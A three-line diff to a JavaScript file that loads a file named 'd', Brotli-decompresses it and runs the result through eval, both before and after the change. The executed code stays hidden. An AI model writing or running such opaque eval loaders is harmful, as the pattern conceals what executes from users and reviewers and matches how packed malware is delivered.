@@ -1,1 +1,3 @@
-eval(require('zlib').brotliDecompressSync(require('fs').readFileSync(__dirname+'/d'))+'')
+let z=require('zlib')
+let b=require("fs").readFileSync(__dirname+"/d")
+eval(""+z.brotliDecompressSync(b))
